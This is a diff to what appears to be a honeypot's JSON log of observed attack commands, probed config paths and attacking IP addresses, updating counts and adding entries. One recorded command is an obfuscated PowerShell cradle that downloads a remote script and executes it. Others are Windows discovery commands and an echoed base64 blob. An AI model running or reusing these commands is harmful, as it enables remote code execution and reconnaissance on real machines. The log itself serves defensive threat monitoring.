@@ -4613,7 +4613,7 @@
     {
       "command": "%windir%\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoP -C \"try{[Net.ServicePointManager]::SecurityProtocol=3072}catch{};function D($p){$r=[Net.WebRequest]::Create($p);$r.UserAgent='Mozilla/5.0';$r.Proxy=$null;$r.AutomaticDecompression=3;(New-Object IO.StreamReader($r.GetResponse().GetResponseStream())).ReadToEnd()};$t=D('https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1');\u0026 ([scriptblock]::Create($t)) c05 v4.showopenai.com 443 \u003choneypot\u003e_443 https://sync.showopenai.com \u003choneypot\u003e:443",
       "category": "download",
-      "times_seen": 203,
+      "times_seen": 207,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-25",
@@ -4928,7 +4928,7 @@
     {
       "command": "echo pong",
       "category": "other",
-      "times_seen": 69,
+      "times_seen": 70,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-25",
@@ -58890,6 +58890,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "echo ARCH=%PROCESSOR_ARCHITECTURE% \u0026 sc query spooler | findstr /i STATE \u0026 dir /b C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\mscoree.dll C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\mscoree.dll 2\u003enul \u0026 echo END",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-25",
+      "last_seen": "2026-12-25",
+      "answered_by": "canned"
+    },
+    {
       "command": "echo AUg72XXwM8BIhf90HGYPH4QAAAAAAA+2DAaAfAwgAHUPSP/ASDvHde1Ix8D/////SIHEKAEAAEFeX15bw8zMzMzMzMzMzOmL7P//zMzMzMzMzMzMzMzpa/r//8zMzMzMzMzMzMzM6av7///MzMzMzMzMzMzMzOmb/P//zMzMSI0FoSsEAEjHQRAAAAAASIlBCEiNBU65AwBIiQFIi8HDzMzMQFNIg+wgSIvZSIvCSI0NAbkDAA9XwEiJC0iNUwhIjUgIDxEC6CsiAABIjQVsKwQASIkDSIvDSIPEIFvDSI0FWSsEAA9XwA8RQQhIiQFIi8HDzMzMQFNIg+wgSIvZSIvCSI0NrbgDAA9XwEiJC0iNUwhIjUgIDxEC6NchAABIjQVgKwQASIkDSIvDSIPEIFvDQFNIg+wwSIvZxkQkKAFIi8JIjQ1suAMAD1fASIlEJCBIiQtIjVMISI1MJCAPEQLokCEAAEiNBRkrBABIiQNIi8NIg8QwW8PMQFNIg+wgSIvZSIvCSI0NKbgDAA9XwEiJC0iNUwhIjUgIDxEC6FMhAABIjQXEKgQASIkDSIvDSIPEIFvDQFNIg+wgSIvZSIvCSI0N7bcDAA9XwEiJC0iNUwhIjUgIDxEC6BchAABIjQW4KgQASIkDSIvDSIPEIFvDQFNIg+wwSIvZxkQkKAFIi8JIjQ2stwMAD1fASIlEJCBIiQtIjVMISI1MJCAPEQLo0CAAAEiNBXEqBABIiQNIi8NIg8QwW8PMQFNIg+w",
       "category": "other",
       "times_seen": 1,
@@ -65487,6 +65496,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "hostname \u003e C:\\Windows\\Temp\\n7dd6af75.txt 2\u003e\u00261",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-25",
+      "last_seen": "2026-12-25",
+      "answered_by": "canned"
+    },
+    {
       "command": "hostname \u003e C:\\Windows\\Temp\\o_ezjxqo.txt 2\u003e\u00261",
       "category": "discovery",
       "times_seen": 1,
@@ -67929,10 +67947,10 @@
     {
       "path": "web.config",
       "kind": "config and ini files",
-      "times_requested": 34,
-      "distinct_sources": 5,
+      "times_requested": 35,
+      "distinct_sources": 6,
       "first_seen": "2026-12-13",
-      "last_seen": "2026-12-23"
+      "last_seen": "2026-12-25"
     },
     {
       "path": ".env.production",
@@ -68312,7 +68330,7 @@
       "ip": "103.211.110.10",
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-25",
-      "requests": 844,
+      "requests": 850,
       "kind": "exploit",
       "source": "observed"
     },
@@ -68382,6 +68400,17 @@
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+      ],
+      "source": "observed"
+    },
+    {
+      "ip": "103.90.160.163",
+      "first_seen": "2026-12-25",
+      "last_seen": "2026-12-25",
+      "requests": 2,
+      "kind": "exploit",
+      "user_agents": [
+        "WinDiag/1.0"
       ],
       "source": "observed"
     },
@@ -68737,7 +68766,7 @@
       "ip": "128.14.224.248",
       "first_seen": "2026-12-19",
       "last_seen": "2026-12-25",
-      "requests": 6951,
+      "requests": 7035,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
@@ -69315,7 +69344,7 @@
       "ip": "158.101.73.70",
       "first_seen": "2026-12-17",
       "last_seen": "2026-12-25",
-      "requests": 861,
+      "requests": 882,
       "kind": "exploit",
       "source": "observed"
     },
@@ -73231,8 +73260,8 @@
     {
       "ip": "58.151.88.135",
       "first_seen": "2026-12-14",
-      "last_seen": "2026-12-19",
-      "requests": 93,
+      "last_seen": "2026-12-25",
+      "requests": 919,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
